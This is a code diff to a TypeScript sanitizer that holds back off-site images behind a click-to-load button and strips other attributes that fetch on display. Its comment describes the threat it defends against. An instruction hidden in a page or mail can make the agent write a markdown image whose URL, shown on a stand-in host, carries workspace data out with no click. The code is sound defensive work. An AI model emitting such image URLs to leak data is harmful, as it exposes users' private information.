@@ -16,6 +16,8 @@ import createDOMPurify from "dompurify";
  *   and send it somewhere. A task list's tick box stays, switched off, the
  *   way marked writes it (boards.tsx switches its own on again).
  *
+ * - no picture from another site until the person asks for it (below).
+ *
  * An instance of its own, so the hooks touch nothing else that sanitizes
  * (deck-text.ts: a slide keeps its styles, inside its scaled stage).
  */
@@ -48,5 +50,87 @@ const OPTIONS = {
   ALLOW_DATA_ATTR: false,
 };
 
-/** `html` (from marked) with nothing in it but formatting. */
-export const safeHtml = (html: string): string => purify.sanitize(html, OPTIONS);
+/* ---------- pictures from elsewhere ---------- */
+
+/**
+ * A picture from another site is not loaded until the person asks for it.
+ * Loading it is a request to that site, sent when the text is merely read —
+ * and the address is the agent's to write: `![](https://elsewhere.example/p.png?what-it-just-read)`
+ * takes something out of the workspace without a click, which is all an
+ * instruction hidden in a page or a mail needs. So where the text shows a
+ * picture from elsewhere there is a button naming the site; a click loads
+ * that one address, for as long as the page is open. Pictures of the
+ * workspace itself (this address, `data:`, `blob:`) show as before.
+ *
+ * Whatever else would fetch from elsewhere just by being shown — a video
+ * and its poster, a table's background, a picture inside an SVG — is not
+ * part of text and loses that address.
+ */
+const loaded = new Set<string>();
+
+/** The address as the browser would fetch it, when that leaves this origin; "" when it stays. */
+function elsewhere(value: string | null): string {
+  if (!value) return "";
+  let url: URL;
+  try {
+    url = new URL(value, document.baseURI);
+  } catch {
+    return "";
+  }
+  if (url.protocol === "data:" || url.protocol === "blob:") return "";
+  return url.origin === location.origin ? "" : url.href;
+}
+
+const REMOTE = "remote-image";
+const FETCHED_BY_SHOWING = ["src", "poster", "background", "srcset", "data", "href", "xlink:href"];
+
+function holdBack(html: string): string {
+  if (!/<(img|video|audio|source|track|image|use|feimage|picture)\b|\sbackground\s*=/i.test(html)) return html;
+  const box = document.createElement("template");
+  box.innerHTML = html;
+  for (const el of Array.from(box.content.querySelectorAll("*"))) {
+    const tag = el.localName.toLowerCase();
+    if (tag === "a") continue; // a link is followed by a click, not by being shown
+    if (tag === "img") {
+      const src = elsewhere(el.getAttribute("src"));
+      if (!src || loaded.has(src)) continue;
+      const button = document.createElement("button");
+      button.type = "button";
+      button.className = REMOTE;
+      button.dataset.remoteSrc = src;
+      for (const keep of ["alt", "title", "width", "height"]) if (el.hasAttribute(keep)) button.setAttribute(`data-${keep}`, el.getAttribute(keep)!);
+      button.title = src;
+      const alt = el.getAttribute("alt")?.trim();
+      button.textContent = `${alt ? `${alt} — ` : ""}load picture from ${new URL(src).host}`;
+      el.replaceWith(button);
+      continue;
+    }
+    for (const name of FETCHED_BY_SHOWING) if (elsewhere(el.getAttribute(name))) el.removeAttribute(name);
+  }
+  return box.innerHTML;
+}
+
+/** The click that loads a held-back picture: wherever the text stands, so one listener for the page. */
+function showOnClick(e: MouseEvent): void {
+  const button = e.target instanceof Element ? e.target.closest<HTMLElement>(`button.${REMOTE}[data-remote-src]`) : null;
+  if (!button) return;
+  // A picture is often a link's content: the click is for the picture.
+  e.preventDefault();
+  e.stopPropagation();
+  const src = button.dataset.remoteSrc!;
+  loaded.add(src);
+  const img = document.createElement("img");
+  img.src = src;
+  for (const keep of ["alt", "title", "width", "height"]) if (button.dataset[keep] !== undefined) img.setAttribute(keep, button.dataset[keep]!);
+  button.replaceWith(img);
+}
+if (typeof document !== "undefined") document.addEventListener("click", showOnClick, true);
+
+/**
+ * `html` (from marked) with nothing in it but formatting. `pictures: "all"` is for a sheet the person asked for
+ * (the print export): there the pictures from elsewhere belong to the result.
+ */
+export const safeHtml = (html: string, opts: { pictures?: "all" } = {}): string => {
+  const clean = purify.sanitize(html, OPTIONS);
+  return opts.pictures === "all" ? clean : holdBack(clean);
+};
